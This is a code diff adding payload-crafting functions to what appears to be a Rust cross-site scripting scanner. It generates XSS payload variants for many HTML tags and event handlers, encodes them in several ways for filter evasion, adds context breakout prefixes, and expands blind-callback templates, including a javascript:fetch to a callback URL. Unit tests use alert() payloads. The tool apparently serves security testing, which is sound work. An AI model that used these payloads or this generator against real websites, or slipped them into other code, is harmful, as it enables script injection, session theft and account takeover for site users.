@@ -138,3 +138,150 @@ pub fn blind(callback: &str) -> Vec<String> {
         format!("javascript:fetch('{cb}')"),
     ]
 }
+
+/// Expand manual-crafting placeholders: {marker} -> reflection marker,
+/// {callback} -> blind callback URL (left as-is if none supplied;
+/// callers validate that case and error clearly).
+pub fn expand_template(s: &str, callback: Option<&str>) -> String {
+    let mut out = s.replace("{marker}", MARKER);
+    if let Some(cb) = callback {
+        out = out.replace("{callback}", cb.trim_end_matches('/'));
+    }
+    out
+}
+
+/// Named encoders for `payloads --encode`: entity | url | double-url |
+/// unicode | case | hex (aliases accepted). None = unknown name.
+pub fn encode_named(name: &str, s: &str) -> Option<String> {
+    Some(match name.to_ascii_lowercase().as_str() {
+        "entity" | "html-entity" | "decimal" => s.chars().map(|c| {
+            if "<>\"'`/()".contains(c) { format!("&#{};", c as u32) } else { c.to_string() }
+        }).collect(),
+        "hex" | "html-hex" => s.chars().map(|c| {
+            if "<>\"'`/()".contains(c) { format!("&#x{:x};", c as u32) } else { c.to_string() }
+        }).collect(),
+        "url" => encode("url", s),
+        "double-url" | "double_url" => encode("double_url", s),
+        "unicode" | "unicode-js" => encode("unicode_js_escape", s),
+        "case" | "case-toggle" => encode("case_toggle", s),
+        "none" | "raw" => s.to_string(),
+        _ => return None,
+    })
+}
+
+pub const ENCODE_NAMES: &[&str] = &["entity", "url", "double-url", "unicode", "case", "hex"];
+
+fn default_event(tag: &str) -> &'static str {
+    match tag {
+        "img" | "video" | "audio" | "source" => "onerror",
+        "details" => "ontoggle",
+        "input" | "select" | "textarea" => "onfocus",
+        "a" => "onclick",
+        _ => "onload", // svg, body, iframe, math, ...
+    }
+}
+
+/// Manual payload crafting: generate variants for a tag/event/attr combo.
+/// `attr` is inserted verbatim (e.g. "src=x", "autofocus", "href=#").
+/// `js` is the handler body (default alert(1) at the CLI layer).
+pub fn craft(tag: &str, event: Option<&str>, attr: Option<&str>, js: &str) -> Vec<String> {
+    let tag = tag.to_ascii_lowercase();
+    let ev = event.map(|e| e.to_ascii_lowercase())
+        .unwrap_or_else(|| default_event(&tag).to_string());
+    let a = attr.map(|x| format!(" {}", x.trim())).unwrap_or_default();
+    let mut out: Vec<String> = match tag.as_str() {
+        "script" => vec![
+            format!("<script{a}>{js}</script>"),
+            format!("<ScRiPt{a}>{js}</ScRiPt>"),
+            format!("<script{a}/src=data:,x>{js}</script>"),
+        ],
+        "a" => vec![
+            format!("<a{a} href=\"javascript:{js}\">click</a>"),
+            format!("<a{a} href='javascript:{js}'>click</a>"),
+            format!("<a{a} {ev}=\"{js}\">click</a>"),
+            format!("<a{a}/{ev}={js}>click</a>"),
+        ],
+        "iframe" => vec![
+            format!("<iframe{a} srcdoc=\"<script>{js}</script>\"></iframe>"),
+            format!("<iframe{a} {ev}=\"{js}\"></iframe>"),
+            format!("<iframe{a}/{ev}={js}>"),
+        ],
+        "img" => vec![
+            format!("<img{a} src=x {ev}=\"{js}\">"),
+            format!("<img{a} src=x {ev}={js}>"),
+            format!("<img{a}/src=x/{ev}={js}>"),
+            format!("<img{a} src=x {ev}=`{js}`>"),
+        ],
+        "input" => vec![
+            format!("<input{a} autofocus {ev}=\"{js}\">"),
+            format!("<input{a} autofocus {ev}={js}>"),
+        ],
+        "details" => vec![
+            format!("<details{a} open {ev}=\"{js}\">x</details>"),
+            format!("<details{a} open {ev}={js}>x</details>"),
+        ],
+        _ => vec![
+            format!("<{tag}{a} {ev}=\"{js}\">"),
+            format!("<{tag}{a} {ev}={js}>"),
+            format!("<{tag}{a}/{ev}={js}>"),
+            format!("<{tag}{a} {ev}=`{js}`>"),
+        ],
+    };
+    // Case-mangled variant of the first form (filter evasion)
+    if let Some(first) = out.first().cloned() {
+        out.push(encode("case_toggle", &first));
+    }
+    out.sort();
+    out.dedup();
+    out
+}
+
+/// Prefix crafted/custom payloads for the reflection context
+/// (quote-breakout for attribute contexts).
+pub fn context_prefix(ctx: &Context) -> &'static str {
+    match ctx {
+        Context::AttributeDouble => "\">",
+        Context::AttributeSingle => "'>",
+        Context::Comment => "-->",
+        Context::Css => "</style>",
+        _ => "",
+    }
+}
+
+#[cfg(test)]
+mod craft_tests {
+    use super::*;
+
+    #[test]
+    fn template_expansion() {
+        assert_eq!(expand_template("<svg onload=alert('{marker}')>", None),
+            format!("<svg onload=alert('{MARKER}')>"));
+        assert_eq!(expand_template("<script src={callback}/x></script>", Some("https://cb.test/")),
+            "<script src=https://cb.test/x></script>");
+        // no callback: placeholder left for caller to reject
+        assert!(expand_template("{callback}", None).contains("{callback}"));
+    }
+
+    #[test]
+    fn named_encoders() {
+        assert_eq!(encode_named("entity", "<svg>").unwrap(), "&#60;svg&#62;");
+        assert_eq!(encode_named("hex", "<svg>").unwrap(), "&#x3c;svg&#x3e;");
+        assert_eq!(encode_named("url", "<a b>").unwrap(), "%3C%61%20%62%3E");
+        assert!(encode_named("double-url", "<").unwrap().starts_with("%25"));
+        assert!(encode_named("unicode", "<").unwrap().contains("\\u003c"));
+        assert_eq!(encode_named("case", "svg").unwrap(), "SvG");
+        assert!(encode_named("bogus", "x").is_none());
+    }
+
+    #[test]
+    fn craft_variants() {
+        let v = craft("svg", None, None, "alert(1)");
+        assert!(v.iter().any(|p| p == "<svg onload=\"alert(1)\">"));
+        assert!(v.iter().any(|p| p == "<svg/onload=alert(1)>"));
+        let v = craft("img", Some("onerror"), Some("alt=x"), "alert(2)");
+        assert!(v.iter().any(|p| p.contains("alt=x") && p.contains("onerror")));
+        let v = craft("script", None, None, "alert(3)");
+        assert!(v.iter().any(|p| p == "<script>alert(3)</script>"));
+        assert_eq!(context_prefix(&Context::AttributeDouble), "\">");
+    }
+}
